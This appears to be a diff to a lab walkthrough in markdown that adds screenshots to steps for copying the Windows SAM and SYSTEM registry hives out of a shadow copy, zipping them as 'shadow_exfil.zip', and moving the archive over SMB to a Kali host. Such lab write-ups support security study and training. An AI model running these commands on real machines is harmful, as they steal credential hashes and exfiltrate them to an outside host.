@@ -299,13 +299,20 @@ copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SA
 copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM" C:\temp\SYSTEM_shadow
 ```
 Output:<br>
+<img width="750" height="197" alt="image" src="https://github.com/user-attachments/assets/18f3dbf5-407a-48ca-a42e-a0a98c8cc092" />
 
-Files in temp:
+
+Files in temp:<br>
+<img width="217" height="182" alt="image" src="https://github.com/user-attachments/assets/1ded181c-ed4e-4808-a643-84ab88dfd34d" />
+
 
 ### Compress
 ```
 powershell -Command "Compress-Archive -Path C:\temp\SAM_shadow,C:\temp\SYSTEM_shadow -DestinationPath C:\temp\shadow_exfil.zip -Force"
 ```
+<img width="738" height="77" alt="image" src="https://github.com/user-attachments/assets/6cc67b75-ee6d-4132-8ec8-3eb8a1479ea3" />
+
+
 ### Transfer via SMB:
 On Kali:
 ```
@@ -313,15 +320,18 @@ sudo service smbd start
 ```
 On windows:
 ```
-net use \\10.0.17.39\exfil Password123 /user:champuser
+net use \\<KALI_IP>\exfil <samba password> /user:champuser
 copy C:\temp\shadow_exfil.zip \\10.0.17.39\exfil\shadow_exfil.zip
 net use \\10.0.17.39\exfil /delete
 ```
+
 ### Extract
 ```
 unzip /home/kali/Desktop/smb_exfil/shadow_exfil.zip -d /home/kali/Desktop/smb_exfil/shadow_extracted/
-ls -lh /home/kali/Desktop/smb_exfil/shadow_extracted/
 ```
+Extracted files:<br>
+<img width="415" height="135" alt="image" src="https://github.com/user-attachments/assets/70d80f80-8426-4690-a0a1-18c25d55404e" />
+
 
 ## Report
 
